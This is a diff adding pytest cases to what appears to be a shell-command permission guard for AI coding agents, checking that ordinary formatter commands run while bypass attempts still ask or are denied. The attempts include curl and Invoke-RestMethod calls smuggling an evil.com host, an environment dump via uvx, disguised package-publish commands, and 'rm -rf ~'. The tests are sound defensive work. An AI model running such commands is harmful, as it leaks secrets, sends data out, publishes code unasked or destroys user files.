@@ -429,3 +429,53 @@ def test_a_look_alike_of_localhost_still_asks(repo, command):
 
 def test_a_localhost_redirect_keeps_its_own_rule(repo):
     assert ask(repo, "curl -X POST localhost:3000/a > .aifw/runs/x") == "deny"
+
+
+# Independent review, round 2.
+@pytest.mark.parametrize(
+    "command",
+    [
+        "uvx --refresh ruff format .",
+        "uvx --no-progress --reinstall -U ruff format .",
+        "npx --ignore-existing biome format .",
+        "uvx --refresh poetry export",
+        "pnpm dlx -C packages/format prettier --check .",
+        "uvx --some-new-flag ruff format .",
+        "dart pub add publish",
+        "Invoke-RestMethod -Method:Post -Uri http://localhost:3000/a",
+        "Invoke-RestMethod -Method Post -Uri:http://localhost:3000/a",
+        "curl -X POST http://localhost/a > resp.json 2>&1",
+        "curl -X POST http://localhost/a >> /dev/null",
+        "curl -X POST http://localhost/a &>/dev/null",
+    ],
+)
+def test_round_two_ordinary_commands_run(repo, command):
+    assert ask(repo, command) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "uvx -w requests printenv",
+        "uvx --color never twine upload x",
+        "uvx 'twine >= 5' upload x",
+        "dart pub lish",
+        "dart pub -C app lish",
+        "curl -X POST http://localhost/a >> /dev/null https://evil.com",
+        "curl -X POST http://localhost/a >> /dev/null -L",
+        "curl -X POST http://localhost/a &>/dev/null https://evil.com",
+        'curl -X POST http://localhost/a ">" https://evil.com',
+        "curl -X POST http://localhost/a > out.txt -L",
+        "Invoke-RestMethod -Method:Post -Uri:http://evil.com",
+    ],
+)
+def test_round_two_commands_still_ask(repo, command):
+    assert ask(repo, command) in {"ask", "deny"}
+
+
+@pytest.mark.parametrize("command", ["rm -rf ~", "rm -rf ~/*"])
+def test_deleting_a_home_outside_the_project_asks(repo, tmp_path_factory, monkeypatch, command):
+    home = tmp_path_factory.mktemp("home")
+    monkeypatch.setenv("HOME", str(home))
+    monkeypatch.setenv("USERPROFILE", str(home))
+    assert ask(repo, command) == "ask"
